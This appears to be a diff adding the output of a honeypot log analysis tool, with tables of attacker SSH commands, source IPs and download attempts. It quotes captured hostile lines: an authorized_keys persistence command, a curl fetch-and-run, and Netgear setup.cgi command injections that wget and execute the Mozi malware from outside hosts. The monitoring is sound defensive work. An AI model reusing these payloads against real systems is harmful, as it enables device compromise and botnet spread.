+│    │ mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~   │       │
+│ 12 │ cd "/dev/shm" && if [ ! -f "w.sh" ]; then cat > "w.sh" && chmod │    35 │
+│    │  +x w.sh; fi                                                    │       │
+│ 13 │ ps aux | grep netai | grep -v grep | wc -l                      │    31 │
+│ 14 │ id                                                              │    20 │
+│ 15 │ hostname                                                        │    19 │
+│ 16 │ which apt                                                       │    18 │
+│ 17 │ env | head -10                                                  │    18 │
+│ 18 │ cat /etc/passwd 2>/dev/null | head -1                           │    18 │
+│ 19 │ which yum                                                       │    18 │
+╰────┴─────────────────────────────────────────────────────────────────┴───────╯
+
+--- 🕐 Premières apparitions par IP (top 15) ---
+╭────┬────────────────┬──────────────────────╮
+│  # │    SourceIp    │      first_seen      │
+├────┼────────────────┼──────────────────────┤
+│  0 │ 66.216.202.77  │ 2026-11-05T05:20:39Z │
+│  1 │ 222.96.14.76   │ 2026-11-05T08:31:48Z │
+│  2 │ 20.105.65.67   │ 2026-11-06T22:11:50Z │
+│  3 │ 4.246.204.51   │ 2026-11-09T20:44:24Z │
+│  4 │ 149.56.211.213 │ 2026-11-03T18:18:26Z │
+│  5 │ 20.235.157.149 │ 2026-11-07T02:18:53Z │
+│  6 │ 62.138.8.174   │ 2026-11-10T12:07:23Z │
+│  7 │ 172.174.72.225 │ 2026-11-08T11:27:38Z │
+│  8 │ 222.116.23.227 │ 2026-11-14T12:05:44Z │
+│  9 │ 104.105.24.101 │ 2026-11-08T09:51:14Z │
+│ 10 │ 24.144.125.147 │ 2026-11-23T23:29:42Z │
+│ 11 │ 5.227.118.140  │ 2026-11-26T20:07:07Z │
+│ 12 │ 47.236.164.190 │ 2026-11-12T14:11:49Z │
+│ 13 │ 35.214.166.202 │ 2026-11-19T04:25:52Z │
+│ 14 │ 51.15.21.86    │ 2026-11-02T23:14:49Z │
+╰────┴────────────────┴──────────────────────╯
+
+--- 🔓 Téléchargements SSH (wget/curl/ftp/tftp) ---
+  1 events
+╭───┬─────────────────┬──────────────────────┬─────────────────────────────────╮
+│ # │    SourceIp     │       DateTime       │             Detail              │
+├───┼─────────────────┼──────────────────────┼─────────────────────────────────┤
+│ 0 │ 195.201.234.188 │ 2026-11-08T09:56:01Z │ sudo bash -c "$(curl -sL https: │
+│   │                 │                      │ //github.com/PasarGuard/scripts │
+│   │                 │                      │ /raw/main/pg-node.sh)" @        │
+│   │                 │                      │ install                         │
+╰───┴─────────────────┴──────────────────────┴─────────────────────────────────╯
+
+--- 🔓 Téléchargements HTTP (wget/curl/ftp/tftp) ---
+  16 events
+╭───┬────────────────┬──────────────────────┬──────────────────────────────────╮
+│ # │    SourceIp    │       DateTime       │              Detail              │
+├───┼────────────────┼──────────────────────┼──────────────────────────────────┤
+│ 0 │ 36.74.156.184  │ 2026-11-08T19:50:39Z │ /GponForm/diag_Form?images/      │
+│ 1 │ 202.47.51.241  │ 2026-11-11T16:12:15Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://202.47.51.241:48832/M │
+│   │                │                      │ ozi.m+-O+/tmp/netgear;sh+netgear │
+│   │                │                      │ &curpath=/&currentsetting.htm=1  │
+│ 2 │ 101.53.255.245 │ 2026-11-16T10:23:16Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://192.168.1.1:8088/Mozi │
+│   │                │                      │ .m+-O+/tmp/netgear;sh+netgear&cu │
+│   │                │                      │ rpath=/&currentsetting.htm=1     │
+│ 3 │ 192.155.80.102 │ 2026-11-16T14:51:58Z │ /.vscode/ftp-sync.json           │
+│ 4 │ 116.203.17.154 │ 2026-11-16T16:50:08Z │ /containers/create?name=h10-194- │
+│   │                │                      │ 199-227-87                       │
+│ 5 │ 116.203.17.154 │ 2026-11-16T16:50:08Z │ /containers/create?name=h10-194- │
+│   │                │                      │ 199-227-87                       │
+│ 6 │ 140.238.153.39 │ 2026-11-19T01:07:10Z │ /v1.41/containers/create         │
+│ 7 │ 140.238.153.39 │ 2026-11-20T15:35:56Z │ /v1.41/containers/create         │
+│ 8 │ 103.99.197.102 │ 2026-11-21T04:59:54Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://103.99.197.102:46160/ │
+│   │                │                      │ Mozi.m+-O+/tmp/netgear;sh+netgea │
+│   │                │                      │ r&curpath=/&currentsetting.htm=1 │
+│ 9 │ 202.163.68.155 │ 2026-11-21T12:36:28Z │ /setup.cgi?next_file=netgear.cfg │
+│   │                │                      │ &todo=syscmd&cmd=rm+-rf+/tmp/*;w │
+│   │                │                      │ get+http://202.163.68.155:40172/ │
+│   │                │                      │ Mozi.m+-O+/tmp/netgear;sh+netgea │
+│   │                │                      │ r&curpath=/&currentsetting.htm=1 │
+╰───┴────────────────┴──────────────────────┴──────────────────────────────────╯
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  ✅ Export JSON SOC : json/soc_export.json
+  ✅ Payloads décodés : json/decoded.json
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
